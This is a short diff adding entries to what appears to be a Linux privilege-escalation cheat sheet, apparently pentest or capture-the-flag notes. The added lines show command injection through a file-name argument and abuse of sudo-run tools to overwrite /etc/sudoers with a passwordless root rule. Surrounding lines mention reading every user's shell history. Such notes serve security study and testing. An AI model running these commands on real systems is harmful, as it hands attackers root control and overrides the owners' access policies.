@@ -336,6 +336,13 @@ find /home -name .bash_history -exec cat {} \;
 try su to switch user to root:   `su root`,   `su` 
 try `timeout 20 ./pspy64 -i 1000`
  
+Abuse some tools to implement `add'<username> ALL=(ALL) NOPASSWD: ALL'> /etc/sudoers `
+```
+e.g.1:   /usr/local/bin/log_reader "1.log&&echo 'observer ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers"
+e.g.2:   
+echo "matryoshka ALL=(ALL) NOPASSWD: ALL" >  images/sudoers.jpg
+sudo ./image_tool -b images/sudoers.jpg /etc/sudoers
+```
   
 ## PE for windows standalone
 winpeas
